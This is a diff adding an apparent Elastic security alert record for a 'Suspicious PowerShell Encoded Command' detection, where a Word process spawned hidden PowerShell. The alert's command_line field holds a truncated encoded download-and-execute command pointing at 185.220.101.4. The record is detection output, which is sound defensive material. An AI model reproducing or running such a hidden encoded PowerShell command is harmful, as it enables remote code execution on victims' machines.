@@ -1,0 +1,38 @@
+{
+  "_index": ".internal.alerts-security.alerts-default-000001",
+  "_id": "9f1c2e7a5b",
+  "_score": null,
+  "_source": {
+    "@timestamp": "2026-11-30T10:15:02.481Z",
+    "kibana.alert.uuid": "4b2f9d0c3e8a7f61b5d2c9e0a1f3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5",
+    "kibana.alert.rule.name": "Suspicious PowerShell Encoded Command",
+    "kibana.alert.rule.rule_id": "5c7d2a4e-0e1f-4b3a-9c8d-7e6f5a4b3c2d",
+    "kibana.alert.rule.uuid": "c0ffee00-1111-2222-3333-444455556666",
+    "kibana.alert.rule.description": "Detects PowerShell launched with an encoded command.",
+    "kibana.alert.severity": "high",
+    "kibana.alert.risk_score": 73,
+    "kibana.alert.workflow_status": "open",
+    "kibana.alert.reason": "process event with process powershell.exe, parent process winword.exe, by CORP\\jdoe on WS-0142 created high alert Suspicious PowerShell Encoded Command.",
+    "kibana.alert.original_time": "2026-11-30T10:14:58.112Z",
+    "kibana.alert.rule.threat": [
+      {
+        "framework": "MITRE ATT&CK",
+        "tactic": {"id": "TA0002", "name": "Execution"},
+        "technique": [
+          {"id": "T1059", "name": "Command and Scripting Interpreter",
+           "subtechnique": [{"id": "T1059.001", "name": "PowerShell"}]}
+        ]
+      }
+    ],
+    "host": {"name": "WS-0142", "hostname": "ws-0142", "ip": ["10.20.30.42", "fe80::1c2:3ff:fe4a:5b6c"], "os": {"family": "windows"}},
+    "user": {"name": "jdoe", "domain": "CORP"},
+    "process": {
+      "name": "powershell.exe",
+      "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA connect 185.220.101.4",
+      "hash": {"sha256": "DE96A6E69944335375DC1AC238336066889D9FFC7D73628EF4FE1B1B160AB32C"},
+      "parent": {"name": "winword.exe"}
+    },
+    "event": {"kind": "signal", "category": ["process"]}
+  }
+}
